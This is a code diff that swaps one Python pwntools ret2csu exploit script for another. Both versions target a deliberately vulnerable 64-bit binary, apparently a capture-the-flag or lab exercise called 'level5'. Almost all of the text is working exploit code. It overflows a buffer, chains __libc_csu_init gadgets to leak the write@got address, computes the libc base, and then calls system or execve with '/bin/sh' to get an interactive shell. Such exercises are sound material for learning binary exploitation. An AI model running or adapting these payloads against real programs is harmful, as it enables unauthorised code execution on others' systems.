@@ -1,31 +1,50 @@
-#!/usr/bin/env python3
-"""ret2csu: use the __libc_csu_init-style gadgets to call write(), then system."""
+from pwn import *
 
-from pwn import ELF, p64, u64
-from common import LIBC64, prove, start
+libc = ELF('/lib/x86_64-linux-gnu/libc.so.6')  
+level5 = ELF('./level5')
+sh = process('./level5')
 
-e, p = start("ret2csu", bits=64)
-libc = ELF(str(LIBC64), checksec=False)
-s = e.symbols
+write_got = level5.got['write']
+read_got = level5.got['read']
+main_addr = level5.symbols['main']
+bss_base = level5.bss()
+csu_front_addr = 0x0000000000400600
+csu_end_addr = 0x000000000040061A
+fakeebp = b'b' * 8
 
-# Stage 1: write(1, write@got, 8), then return to main.
-stage1 = b"A" * 72
-stage1 += p64(s["csu_pop"])
-stage1 += p64(0) + p64(1) + p64(1) + p64(e.got["write"]) + p64(8) + p64(e.got["write"])
-stage1 += p64(s["csu_call"]) + p64(0) * 7 + p64(s["main"])
-p.sendline(stage1)
-leak = p.recvn(8, timeout=3)
-libc_base = u64(leak) - libc.symbols["write"]
-system = libc_base + libc.symbols["system"]
-print(f"[*] write leak = {leak.hex()}  libc_base = {libc_base:#x}  system = {system:#x}")
+def csu(rbx, rbp, r12, r13, r14, r15, last):
+    # pop rbx,rbp,r12,r13,r14,r15
+    # rbx should be 0,
+    # rbp should be 1,enable not to jump
+    # r12 should be the function we want to call
+    # rdi=edi=r15d
+    # rsi=r14
+    # rdx=r13
+    payload = b'a' * 0x80 + fakeebp
+    payload += p64(csu_end_addr) + p64(rbx) + p64(rbp) + p64(r12) + p64(
+        r13) + p64(r14) + p64(r15)
+    payload += p64(csu_front_addr)
+    payload += b'a' * 0x38
+    payload += p64(last)
+    sh.send(payload)
+    time.sleep(1)
 
-# Stage 2: gets(bss, "/bin/sh"), then system(bss).
-bss = s["bss"]
-stage2 = b"A" * 72
-stage2 += p64(s["pop_rdi_ret"]) + p64(bss)
-stage2 += p64(e.plt["gets"])
-stage2 += p64(s["pop_rdi_ret"]) + p64(bss)
-stage2 += p64(system)
-p.sendline(stage2)
-p.sendline(b"/bin/sh")
-prove(p)
+sh.recvuntil(b'Hello, World\n')
+csu(0, 1, write_got, 8, write_got, 1, main_addr)
+
+write_addr = u64(sh.recv(8))
+log.info(f"Leaked write address: {hex(write_addr)}")
+
+libc_base = write_addr - libc.symbols['write']
+log.success(f"Libc base address: {hex(libc_base)}")
+
+execve_addr = libc_base + libc.symbols['execve']
+log.success(f"Execve address: {hex(execve_addr)}")
+
+sh.recvuntil(b'Hello, World\n')
+csu(0, 1, read_got, 16, bss_base, 0, main_addr)
+sh.send(p64(execve_addr) + b'/bin/sh\x00')
+
+sh.recvuntil(b'Hello, World\n')
+csu(0, 1, bss_base, 0, 0, bss_base + 8, main_addr)
+sh.interactive()
